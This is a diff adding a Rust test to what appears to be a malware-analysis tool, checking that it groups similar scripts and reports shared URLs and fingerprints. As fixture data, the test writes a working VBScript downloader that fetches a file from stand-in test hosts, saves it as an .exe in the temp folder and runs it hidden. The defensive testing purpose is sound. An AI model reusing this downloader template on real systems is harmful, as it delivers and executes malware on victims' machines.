@@ -1117,6 +1117,103 @@ fn the_compiled_form_of_macros_is_listed_when_asked_for() {
 }
 
 #[test]
+fn files_of_a_folder_that_are_alike_are_grouped() {
+    let folder = folder("alike");
+    let script = |address: &str, name: &str| {
+        format!(
+            "' {name}\r\nDim shell, request, stream, target\r\nSet shell = CreateObject(\"WScript.Shell\")\r\ntarget = shell.ExpandEnvironmentStrings(\"%TEMP%\") & \"\\{name}.exe\"\r\nSet request = CreateObject(\"MSXML2.XMLHTTP\")\r\nrequest.Open \"GET\", \"{address}\", False\r\nrequest.Send\r\nSet stream = CreateObject(\"ADODB.Stream\")\r\nstream.Type = 1\r\nstream.Open\r\nstream.Write request.responseBody\r\nstream.SaveToFile target, 2\r\nshell.Run target, 0, False\r\n"
+        )
+    };
+    fs::write(
+        folder.join("one.vbs"),
+        script("http://one.example.test/a.bin", "invoice"),
+    )
+    .unwrap();
+    fs::write(
+        folder.join("two.vbs"),
+        script("https://two.example.test/x/y.dll", "order"),
+    )
+    .unwrap();
+    fs::write(
+        folder.join("three.vbs"),
+        "Dim count\r\nFor count = 1 To 10\r\n  WScript.Echo \"line \" & count\r\nNext\r\nWScript.Echo \"http://one.example.test/a.bin\"\r\nWScript.Quit 0\r\n",
+    )
+    .unwrap();
+    fs::write(
+        folder.join("four.vbs"),
+        "WScript.Echo \"nothing in common\"\r\n",
+    )
+    .unwrap();
+    let reports = folder.join("reports");
+    let output = analyzer()
+        .arg("--batch-dir")
+        .arg(&folder)
+        .args(["--iocs", "-o"])
+        .arg(&reports)
+        .output()
+        .unwrap();
+    assert!(output.status.success(), "{}", text(&output));
+    assert!(text(&output).contains("Groups of files that have something in common: 1"));
+
+    let batch = saved(&reports, ".json")
+        .into_iter()
+        .map(|path| json(&path))
+        .find(|report| report.get("similar_files").is_some())
+        .unwrap();
+    let groups = batch["similar_files"].as_array().unwrap();
+    assert_eq!(groups.len(), 1, "{groups:?}");
+    // One and two are the same script with other texts; three names the address of one
+    assert_eq!(
+        groups[0]["files"],
+        serde_json::json!(["one.vbs", "three.vbs", "two.vbs"])
+    );
+    let shared = groups[0]["shared"].as_array().unwrap();
+    let of = |kind: &str| shared.iter().find(|one| one["kind"] == kind).unwrap();
+    assert_eq!(
+        of("macro")["files"],
+        serde_json::json!(["one.vbs", "two.vbs"])
+    );
+    assert_eq!(of("url")["value"], "http://one.example.test/a.bin");
+    assert_eq!(
+        of("url")["files"],
+        serde_json::json!(["one.vbs", "three.vbs"])
+    );
+
+    // The report of a file has its fingerprints, and they add nothing to the score
+    let one = saved(&reports, ".json")
+        .into_iter()
+        .map(|path| json(&path))
+        .find(|report| {
+            report["metadata"]["path"]
+                .as_str()
+                .is_some_and(|path| path.ends_with("one.vbs"))
+        })
+        .unwrap();
+    let kinds: Vec<&str> = one["fingerprints"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|print| print["kind"].as_str().unwrap())
+        .collect();
+    assert_eq!(kinds, ["code_sketch", "macro", "url"]);
+    let listed = fs::read_to_string(&saved(&reports, ".csv")[0]).unwrap();
+    assert!(
+        listed.contains(",fingerprint,http://one.example.test/a.bin,url"),
+        "{listed}"
+    );
+    let summary = saved(&reports, ".txt")
+        .into_iter()
+        .map(|path| fs::read_to_string(path).unwrap())
+        .find(|text| text.contains("Files That Have Something In Common"))
+        .unwrap();
+    assert!(summary.contains("Group 1 (3 files)"), "{summary}");
+    assert!(
+        summary.contains("  shared by 2: url http://one.example.test/a.bin"),
+        "{summary}"
+    );
+}
+
+#[test]
 fn rules_are_matched_and_techniques_are_named() {
     let folder = folder("rules");
     let script = folder.join("get.vbs");
